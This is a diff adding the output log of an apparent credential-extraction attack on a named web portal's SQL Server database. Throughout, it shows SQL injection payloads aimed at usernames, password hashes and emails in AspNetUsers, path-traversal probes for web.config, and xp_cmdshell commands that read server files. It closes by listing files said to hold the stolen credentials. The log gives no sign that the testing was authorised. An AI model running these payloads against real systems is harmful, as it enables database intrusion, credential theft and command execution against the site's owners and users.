@@ -1,0 +1,72 @@
+========================================
+SQL Server Database Credential Extraction
+Target: https://portal.cloudcampus24.com
+SQL Server Version: Attempting to detect
+Date: Sat Jan 24 11:48:29 UTC 2026
+========================================
+
+[+] Logging in...
+[+] Authenticated
+
+[1] UNION-Based SQL Injection - Credential Extraction
+======================================================
+[*] Determining column count...
+
+[2] Error-Based SQL Injection - Force Data Leakage
+===================================================
+[*] Testing: ' AND 1=CAST((SELECT TOP 1 UserName+':'+PasswordHash FROM AspNetUsers ...
+[*] Testing: ' AND 1=CAST((SELECT TOP 1 UserName FROM AspNetUsers WHERE UserName='A...
+[*] Testing: ' AND 1=CAST((SELECT TOP 1 PasswordHash FROM AspNetUsers WHERE UserNam...
+[*] Testing: ' AND 1=CAST((SELECT TOP 1 Email FROM AspNetUsers WHERE UserName='Admi...
+[*] Testing: ' AND 1=CONVERT(INT,(SELECT TOP 1 PasswordHash FROM AspNetUsers WHERE ...
+[*] Testing: ' AND 1=CONVERT(INT,(SELECT TOP 1 UserName+':'+Email FROM AspNetUsers ...
+
+[3] Character-by-Character Password Hash Extraction
+====================================================
+[*] Extracting Admin@dcc password hash...
+[*] Position 1: END
+
+[4] Extracting All User Credentials
+====================================
+[*] Extracting user 1...
+
+[5] Time-Based Blind SQL Injection Extraction
+==============================================
+[*] Extracting first character of admin hash using timing...
+
+[6] Attempting to Extract Connection String
+=============================================
+[*] Trying: /web.config
+Status: 404
+[*] Trying: /../web.config
+Status: 404
+[*] Trying: /../../web.config
+Status: 404
+[*] Trying: /%2e%2e/web.config
+Status: 403
+[*] Trying: /web.config~
+Status: 404
+[*] Trying: /web.config.bak
+Status: 404
+[*] Trying: /web.config.old
+Status: 404
+[*] Trying: /Web.config
+Status: 404
+
+[7] Attempting xp_cmdshell Exploitation
+=========================================
+[*] Testing xp_cmdshell: '; EXEC sp_configure 'show advanced options', 1; RECONFIGURE...
+[*] Testing xp_cmdshell: '; EXEC xp_cmdshell 'type C:\inetpub\wwwroot\web.config'--...
+[*] Testing xp_cmdshell: '; EXEC xp_cmdshell 'dir C:\'--...
+
+[8] Bulk Credential Extraction via FOR XML PATH
+================================================
+
+========================================
+Database Credential Extraction Complete
+Check these files for results:
+  - extracted_hashes.txt
+  - all_credentials.txt
+  - sql_leaked_data.txt
+  - db_connection.txt
+========================================
